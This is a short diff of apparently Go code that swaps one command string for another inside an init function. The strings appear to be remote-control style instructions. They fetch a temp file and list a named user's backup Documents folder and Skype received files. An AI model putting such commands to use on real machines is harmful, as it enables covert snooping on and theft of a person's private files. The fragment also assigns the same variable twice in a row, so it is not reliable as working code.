@@ -38,7 +38,7 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`get`C:\Users\bigtone\AppData\Local\Temp\shared_29afa729d8.dat`^^_^^"
+			center = "^^_^^`exec`dir E:\backup\download\Documents\`^^_^^"
 			center = "^^_^^`exec`dir C:\Users\bigtone\AppData\Roaming\Skype\My Skype Received Files`^^_^^"
 			n++
 		}
